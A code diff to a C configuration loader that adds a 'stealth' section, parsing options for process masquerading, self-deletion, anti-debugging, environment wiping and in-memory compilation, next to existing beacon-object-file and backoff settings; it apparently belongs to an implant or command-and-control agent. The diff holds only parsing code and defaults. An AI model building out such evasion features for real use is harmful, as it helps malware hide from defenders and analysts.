@@ -617,6 +617,60 @@ static void parse_bof(const char *p, const char *end, bsb_config_t *cfg)
     }
 }
 
+static void parse_stealth(const char *p, const char *end, bsb_config_t *cfg)
+{
+    while (p < end)
+    {
+        p = skip_ws(p, end);
+        if (p >= end || *p == '}')
+            return;
+        char key[64];
+        if (!read_string(&p, end, key, sizeof(key)))
+            return;
+        if (!expect(&p, end, ':'))
+            return;
+        if (!strcmp(key, "masq"))
+        {
+            if (!read_string(&p, end, cfg->stealth.masq, sizeof(cfg->stealth.masq)))
+                return;
+        }
+        else if (!strcmp(key, "self_delete"))
+        {
+            if (!read_bool(&p, end, &cfg->stealth.self_delete))
+                return;
+        }
+        else if (!strcmp(key, "anti_debug"))
+        {
+            if (!read_bool(&p, end, &cfg->stealth.anti_debug))
+                return;
+        }
+        else if (!strcmp(key, "wipe_env"))
+        {
+            if (!read_bool(&p, end, &cfg->stealth.wipe_env))
+                return;
+        }
+        else if (!strcmp(key, "seal_state"))
+        {
+            if (!read_bool(&p, end, &cfg->stealth.seal_state))
+                return;
+        }
+        else if (!strcmp(key, "compile_in_memory"))
+        {
+            if (!read_bool(&p, end, &cfg->stealth.compile_in_memory))
+                return;
+        }
+        else
+        {
+            p = skip_value(p, end);
+            if (!p)
+                return;
+        }
+        p = skip_ws(p, end);
+        if (p < end && *p == ',')
+            p++;
+    }
+}
+
 static void parse_backoff(const char *p, const char *end, bsb_config_t *cfg)
 {
     while (p < end)
@@ -679,6 +733,12 @@ int bsb_config_load(const char *path, bsb_config_t *cfg, char *err, size_t errle
     cfg->bof.output_buffer_size = 65536;
     cfg->backoff.base_seconds = 6;
     cfg->backoff.max_seconds = 300;
+    cfg->stealth.masq[0] = '\0';
+    cfg->stealth.self_delete = 0;
+    cfg->stealth.anti_debug = 0;
+    cfg->stealth.wipe_env = 0;
+    cfg->stealth.seal_state = 1;
+    cfg->stealth.compile_in_memory = 1;
     cfg->network.verify_tls = 0;
     cfg->network.count = 0;
     cfg->network.cert_fingerprint_sha256[0] = '\0';
@@ -781,6 +841,8 @@ int bsb_config_load(const char *path, bsb_config_t *cfg, char *err, size_t errle
             parse_bof(section_start, section_end, cfg);
         else if (!strcmp(key, "backoff"))
             parse_backoff(section_start, section_end, cfg);
+        else if (!strcmp(key, "stealth"))
+            parse_stealth(section_start, section_end, cfg);
         p = close + 1;
         p = skip_ws(p, end);
         if (p < end && *p == ',')
